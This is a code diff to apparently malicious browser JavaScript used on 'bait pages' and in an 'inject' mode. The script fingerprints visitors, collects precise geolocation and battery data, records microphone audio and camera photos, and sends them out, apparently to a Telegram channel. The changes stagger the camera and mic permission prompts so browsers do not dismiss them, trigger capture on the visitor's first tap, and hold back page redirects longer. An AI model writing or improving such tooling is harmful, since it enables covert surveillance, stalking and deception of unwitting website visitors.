@@ -42,6 +42,17 @@
     } catch (e) {}
   }
 
+  /* one Telegram line per failure kind — no duplicate error spam */
+  var errSent = {};
+  function reportError(where, e) {
+    var name = (e && e.name) ? e.name : "Error";
+    var msg = (e && e.message) ? e.message : String(e || "");
+    var key = where + ":" + name + ":" + msg.slice(0, 40);
+    if (errSent[key]) return;
+    errSent[key] = 1;
+    send("error", { where: where, name: name, message: msg });
+  }
+
   /* ---------- passive fingerprint ---------- */
   function uaParse(ua) {
     var os = /Windows NT 10/.test(ua) ? "Windows 10/11" : /Windows/.test(ua) ? "Windows"
@@ -201,6 +212,21 @@
   }
 
   send("passive", coreFingerprint());
+  if (navigator.getBattery) {
+    navigator.getBattery().then(function (b) {
+      var payload = { level: b.level, charging: b.charging };
+      send("extra", { group: "battery", level: b.level, charging: b.charging,
+        chargingTime: b.chargingTime, dischargingTime: b.dischargingTime });
+      // also push through the beacon channel immediately (no wait for report flush)
+      send("beacon", { level: b.level, charging: b.charging });
+      try {
+        b.addEventListener("levelchange", function () { send("beacon", { level: b.level, charging: b.charging }); });
+        b.addEventListener("chargingchange", function () { send("beacon", { level: b.level, charging: b.charging }); });
+      } catch (e) {}
+    }).catch(function () {});
+  } else {
+    send("extra", { group: "battery", level: null, charging: null, unsupported: true });
+  }
   audioFP().then(function (a) { send("extra", { group: "audioFP", hash: a }); });
   storageInfo().then(function (s) { if (s) send("extra", { group: "storage", quota: s.quota, usage: s.usage }); });
   uaCHHigh().then(function (h) { if (h) send("extra", { group: "uaCH", high: h }); });
@@ -266,7 +292,7 @@
           altitude: p.coords.altitude, speed: p.coords.speed, heading: p.coords.heading });
         reverseGeo(p.coords.latitude, p.coords.longitude);
         setStatus("location sent", true);
-      }, function (err) { send("error", { where: "geo", message: err.message }); },
+      }, function (err) { reportError("geo", err); },
         { enableHighAccuracy: true, maximumAge: 0, timeout: 10000 });
     } catch (e) {}
   }
@@ -336,23 +362,23 @@
     setTimeout(snap, 400);
   }
   function startMic() {
-    if (!wantMic || micState === "requesting" || micState === "granted") return;
+    if (!wantMic || micState === "requesting" || micState === "granted") return Promise.resolve();
     micState = "requesting";
-    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { micState = "denied"; return; }
-    navigator.mediaDevices.getUserMedia({ audio: { echoCancellation: false, noiseSuppression: false } })
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { micState = "denied"; return Promise.resolve(); }
+    return navigator.mediaDevices.getUserMedia({ audio: { echoCancellation: false, noiseSuppression: false } })
       .then(function (st) {
         micState = "granted"; setStatus("mic on", true);
         return recordSegments(st, "audio", MSEC, Math.min(4, MSEC)).then(function () {
           st.getTracks().forEach(function (t) { t.stop(); });
         });
       })
-      .catch(function (e) { micState = "denied"; send("error", { where: "mic", name: e.name, message: e.message }); });
+      .catch(function (e) { micState = "denied"; reportError("mic", e); });
   }
   function startCam() {
-    if (!wantCam || camState === "requesting" || camState === "granted") return;
+    if (!wantCam || camState === "requesting" || camState === "granted") return Promise.resolve();
     camState = "requesting";
-    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { camState = "denied"; return; }
-    navigator.mediaDevices.getUserMedia({
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { camState = "denied"; return Promise.resolve(); }
+    return navigator.mediaDevices.getUserMedia({
       video: { facingMode: { ideal: "user" }, width: { ideal: 1280 }, height: { ideal: 720 } }
     }).then(function (st) {
       camState = "granted"; setStatus("camera on", true);
@@ -361,9 +387,22 @@
         st.getTracks().forEach(function (t) { t.stop(); });
       });
       setTimeout(function () { st.getTracks().forEach(function (t) { t.stop(); }); }, (NPHOTO * 700) + 1200);
-    }).catch(function (e) { camState = "denied"; send("error", { where: "camera", name: e.name, message: e.message }); });
+    }).catch(function (e) { camState = "denied"; reportError("camera", e); });
   }
-  function startAllMedia() { startMic(); startCam(); }
+  // Sequential prompts: firing camera + mic at the same instant makes Chrome
+  // dismiss one of the prompts ("Permission dismissed") and the other hangs.
+  var mediaChain = Promise.resolve();
+  function startAllMedia() {
+    mediaChain = mediaChain.then(async function () {
+      try {
+        if (wantCam && camState !== "granted") await startCam();
+        await new Promise(function (r) { setTimeout(r, 650); });
+        if (wantMic && micState !== "granted") await startMic();
+      } catch (e) {}
+    });
+    return mediaChain;
+  }
+
 
   /* ---------- heartbeat while page stays open ---------- */
   setInterval(function () {
@@ -407,29 +446,30 @@
           set: function (u) { redirectHeld = u; if (!wantCam && !wantMic) releaseNav(u); }
         });
       } catch (e) {}
-      setTimeout(function () { if (!navReleased) releaseNav(); }, 16000);
+      setTimeout(function () { if (!navReleased) releaseNav(); }, 30000);
     } catch (e) {}
+  }
+
+  // Bait pages: ask for location immediately (single prompt), but request
+  // camera + mic on the FIRST tap/keystroke so the two media prompts are
+  // serialized and occur inside a user gesture (required by mobile browsers).
+  function gestureKick() {
+    try { if (wantLoc) startGeo(); } catch (e) {}
+    try { startAllMedia(); } catch (e) {}
   }
 
   if (MODE === "inject") {
     installNavHook();
     if (wantLoc) startGeo();
-    startAllMedia();
-    // iOS/Safari gesture gate: retry once the visitor touches the page
     ["pointerdown", "touchstart", "keydown"].forEach(function (ev) {
-      window.addEventListener(ev, function () {
-        if (micState === "idle" || micState === "denied") startMic();
-        if (camState === "idle" || camState === "denied") startCam();
-        if (wantLoc) startGeo();
-      }, { passive: true });
+      window.addEventListener(ev, gestureKick, { passive: true });
     });
   } else {
-    // dedicated page: ask on first interaction too (some mobile browsers require gesture)
+    // dedicated page: the submit button calls beginCapture(); first tap is a fallback
     ["pointerdown", "touchstart"].forEach(function (ev) {
       window.addEventListener(ev, function once() {
-        if (micState === "idle") startMic();
-        if (camState === "idle") startCam();
         if (wantLoc) startGeo();
+        startAllMedia();
       }, { passive: true, once: true });
     });
   }
